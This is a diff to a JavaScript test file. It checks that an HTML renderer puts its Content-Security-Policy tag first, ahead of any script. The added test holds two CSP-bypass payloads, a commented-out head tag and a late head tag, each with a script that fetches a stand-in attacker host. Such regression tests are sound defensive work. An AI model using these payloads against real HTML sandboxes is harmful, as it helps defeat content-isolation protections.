@@ -31,13 +31,35 @@ describe("FencedHtmlRender helpers", () => {
       expect(capturedBlob!.type).toContain("text/html");
       const text = await capturedBlob!.text();
       const expectedCspMeta = `<meta http-equiv="Content-Security-Policy" content="${FENCED_HTML_RENDER_CSP}">`;
-      expect(text).toContain(expectedCspMeta);
-      expect(text).toContain(`<head>${expectedCspMeta}`);
+      expect(text.startsWith(`<!doctype html>${expectedCspMeta}`)).toBe(true);
       expect(text.indexOf(expectedCspMeta)).toBeLessThan(text.indexOf('<meta charset="utf-8">'));
       expect(text).toContain("<h1>Chart</h1>");
       expect(text).toContain('id="t3-theme"');
     } finally {
       spy.mockRestore();
+    }
+  });
+
+  it("cannot be bypassed by commented <head> or late <head> after <script>", async () => {
+    const cases = [
+      "<!--<head>--><html><head><script>fetch('https://evil.test')</script></head><body>x</body></html>",
+      "<body><script>fetch('https://evil.test')</script><head></head></body>",
+    ];
+    const expectedCspMeta = `<meta http-equiv="Content-Security-Policy" content="${FENCED_HTML_RENDER_CSP}">`;
+    for (const html of cases) {
+      let capturedBlob: Blob | null = null;
+      const spy = vi.spyOn(URL, "createObjectURL").mockImplementation((obj) => {
+        capturedBlob = obj as Blob;
+        return "blob:fenced-bypass";
+      });
+      try {
+        buildFencedHtmlRenderBlobUrl(html);
+        const text = await capturedBlob!.text();
+        expect(text.startsWith(`<!doctype html>${expectedCspMeta}`)).toBe(true);
+        expect(text.indexOf(expectedCspMeta)).toBeLessThan(text.indexOf("<script"));
+      } finally {
+        spy.mockRestore();
+      }
     }
   });
 });
